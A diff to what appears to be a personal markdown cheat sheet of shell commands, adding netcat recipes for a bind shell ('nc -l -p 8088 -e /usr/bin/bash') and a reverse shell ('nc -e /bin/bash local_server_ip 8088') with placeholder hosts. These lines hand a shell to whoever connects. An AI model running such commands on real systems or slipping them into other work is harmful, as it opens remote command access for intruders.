@@ -208,3 +208,17 @@ shell commands
     [client]
       netcat -u server_ip_addr 8888
     ```   
+  * create a remote shell
+    ```   
+    [remote server]
+      nc -l -p 8088 -e /usr/bin/bash
+    [local client]
+      nc remote_server_ip 8088
+    ```   
+  * create a reverse shell
+    ```   
+    [local server]
+      nc -l -p 8088
+    [remote client]
+      nc -e /bin/bash local_server_ip 8088
+    ```   
